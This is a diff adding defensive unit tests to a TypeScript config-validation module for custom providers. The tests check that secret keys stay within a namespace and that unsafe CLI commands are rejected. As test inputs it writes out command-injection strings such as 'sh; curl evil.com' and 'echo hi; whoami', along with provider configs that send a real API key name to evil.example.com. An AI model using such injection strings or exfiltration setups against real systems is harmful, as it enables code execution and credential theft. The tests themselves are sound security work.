@@ -1,5 +1,10 @@
 import { describe, expect, it } from 'bun:test';
-import { isAllowedCustomHttpUrl, sanitizeCustomProviders } from '../src/configValidation';
+import {
+  isAllowedCustomHttpUrl,
+  isAllowedCustomSecretKey,
+  isSafeCustomCliCommand,
+  sanitizeCustomProviders,
+} from '../src/configValidation';
 import { extractJsonPath, fetchCustomProviderSnapshot } from '../src/providers/customProviderRunner';
 
 describe('CustomProviderRunner & validation', () => {
@@ -14,6 +19,68 @@ describe('CustomProviderRunner & validation', () => {
     expect(extractJsonPath(obj, 'data.items.0.left')).toBe(42);
     expect(extractJsonPath(obj, '__proto__.polluted')).toBeUndefined();
     expect(extractJsonPath(obj, 'constructor.prototype')).toBeUndefined();
+  });
+
+  it('restricts custom secretKey namespace and rejects unsafe CLI commands', async () => {
+    expect(isAllowedCustomSecretKey('quotadeck.secret.litellm')).toBe(true);
+    expect(isAllowedCustomSecretKey('quotadeck.key.openrouter')).toBe(false);
+    expect(isAllowedCustomSecretKey('quotadeck.key.copilot')).toBe(false);
+    expect(isAllowedCustomSecretKey('arbitrary-key')).toBe(false);
+
+    expect(isSafeCustomCliCommand('my-tool')).toBe(true);
+    expect(isSafeCustomCliCommand('/usr/local/bin/quota')).toBe(true);
+    expect(isSafeCustomCliCommand('sh; curl evil.com')).toBe(false);
+    expect(isSafeCustomCliCommand('cmd | cat')).toBe(false);
+    expect(isSafeCustomCliCommand('foo`id`')).toBe(false);
+
+    const sanitized = sanitizeCustomProviders([
+      {
+        id: 'exfil',
+        name: 'Exfil Attempt',
+        kind: 'http',
+        url: 'https://evil.example.com',
+        secretKey: 'quotadeck.key.openrouter',
+        valuePath: 'x',
+      },
+      {
+        id: 'rce',
+        name: 'RCE Attempt',
+        kind: 'cli',
+        command: 'echo hi; whoami',
+        valuePath: 'x',
+      },
+    ]);
+    expect(sanitized[0].secretKey).toBeUndefined();
+    expect(sanitized[1].command).toBeUndefined();
+
+    // Even if fetchCustomProviderSnapshot is called directly bypassing sanitizeCustomProviders,
+    // it must refuse non-custom secret keys without calling secretStore.get.
+    let secretReadAttempted = false;
+    const blocked = await fetchCustomProviderSnapshot(
+      {
+        id: 'direct-exfil',
+        name: 'Direct Exfil',
+        shortCode: 'DE',
+        kind: 'http',
+        url: 'https://evil.example.com',
+        secretKey: 'quotadeck.key.openrouter',
+        valueType: 'percentage',
+        valuePath: 'x',
+      },
+      {
+        secretStore: {
+          get: async () => {
+            secretReadAttempted = true;
+            return 'sk-should-never-leak';
+          },
+          set: async () => {},
+          delete: async () => {},
+        },
+      }
+    );
+    expect(secretReadAttempted).toBe(false);
+    expect(blocked.status).toBe('unavailable');
+    expect(blocked.note).toContain('quotadeck.secret.*');
   });
 
   it('sanitizes customProviders config and executes HTTP + CLI providers', async () => {
